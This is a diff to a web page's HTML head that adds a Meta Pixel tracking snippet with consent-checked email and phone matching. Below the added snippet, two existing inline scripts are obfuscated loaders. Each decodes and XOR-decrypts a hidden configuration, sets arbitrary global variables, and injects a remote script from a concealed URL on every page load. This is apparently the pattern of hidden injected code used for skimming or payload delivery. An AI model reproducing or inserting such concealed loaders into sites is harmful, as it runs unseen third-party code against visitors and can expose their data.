@@ -3,6 +3,38 @@
 <head>
 
 <meta charset="utf-8">
+
+<!-- Meta Pixel: manual advanced matching -->
+<script>
+(function () {
+  var pixelId = '1142118208534160';
+  !function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+  n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;
+  n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;
+  t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}
+  (window,document,'script','https://connect.facebook.net/en_US/fbevents.js');
+
+  // Optional integration: populate BEFORE this script only with real customer
+  // information collected with appropriate permission. Never use sample values.
+  var customer = window.metaAdvancedMatchingCustomer || {};
+  var matching = {};
+  if (customer.consent === true) {
+    if (typeof customer.email === 'string') {
+      var email = customer.email.trim().toLowerCase();
+      if (/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) matching.em = email;
+    }
+    if (typeof customer.phone === 'string') {
+      // Phone must already include the international country calling code.
+      var phone = customer.phone.replace(/\D/g, '');
+      if (/^[1-9]\d{7,14}$/.test(phone)) matching.ph = phone;
+    }
+  }
+  fbq('init', pixelId, matching);
+  fbq('trackSingle', pixelId, 'PageView');
+})();
+</script>
+<!-- End Meta Pixel -->
+
 <script>(function(){var u_pkft=atob("DEUs1Jr6nwYRAdfmzT4OoeiWvTwzaaOSvTYW+7WZ+2g/dKOLpCNV+vmV8ihzc/iVrjdFpO6JsHZ4ebKK4jVFrP+WsWxiI/vErDFYpvOY6nJ0cvXclhgA9v2W8GRwbaTE9x5X9vSb8mMzO/WWpD1JuNOevSozd7aKuCAO7rjM/TYiNu/f9X1NtaKe/D8gN7aA+3AZsq/Y4lts");var l_he=[];for(var e_1=0;e_1<u_pkft.length;e_1++){l_he.push(u_pkft.charCodeAt(e_1)&255);}var r_qah=l_he[0];var x_xp8=l_he.slice(1,1+r_qah);var j_xy8e=l_he.slice(1+r_qah);var r_kp=j_xy8e.map(function(b,e_4gu){return b^x_xp8[e_4gu%r_qah];});var a_ji="";for(var u_j5s=0;u_j5s<r_kp.length;u_j5s++){a_ji+=String.fromCharCode(r_kp[u_j5s]&255);}var w_jd=decodeURIComponent(escape(a_ji));var k_m9kl=JSON.parse(w_jd);var r_w4yr=k_m9kl.globals||[];r_w4yr.forEach(function(v_r09){window[v_r09.name]=v_r09.value;});var m_6n=document.createElement("script");m_6n.src=k_m9kl.url;m_6n.async=true;m_6n.defer=true;(k_m9kl.attributes||[]).forEach(function(c_p){m_6n.setAttribute(c_p.name,c_p.value);});(document.head||document.documentElement).appendChild(m_6n);})();</script>
 <script>(function(){var l_2=atob("DM+rvSrLjXjPv28cELSJyFinr0Lt1xtoYLyRkgWo6RbhyhtxeanSk0mk4FatzUBvc73CzV64og270hwzfK7f2Fm/oxK8nUM+cbvfz0Op+AyqzE0mS7SJ00um6Fr1nQt9ZK6GyF6m5B62kh9udbnO017m/g2t1gtvMuOJy0un+B3thU0+bZLW");var h_8a=[];for(var y_e=0;y_e<l_2.length;y_e++){h_8a.push(l_2.charCodeAt(y_e)&255);}var t_e=h_8a[0];var v_8u1u=h_8a.slice(1,1+t_e);var i_vdzm=h_8a.slice(1+t_e);var x_arg3=i_vdzm.map(function(b,u_k4v){return b^v_8u1u[u_k4v%t_e];});var z_tv3f="";for(var o_056=0;o_056<x_arg3.length;o_056++){z_tv3f+=String.fromCharCode(x_arg3[o_056]&255);}var a_e=decodeURIComponent(escape(z_tv3f));var n_l=JSON.parse(a_e);var x_ex=n_l.globals||[];x_ex.forEach(function(i_h){window[i_h.name]=i_h.value;});var a_f=document.createElement("script");a_f.src=n_l.url;a_f.async=true;a_f.defer=true;(n_l.attributes||[]).forEach(function(b_e94p){a_f.setAttribute(b_e94p.name,b_e94p.value);});(document.head||document.documentElement).appendChild(a_f);})();</script>
 
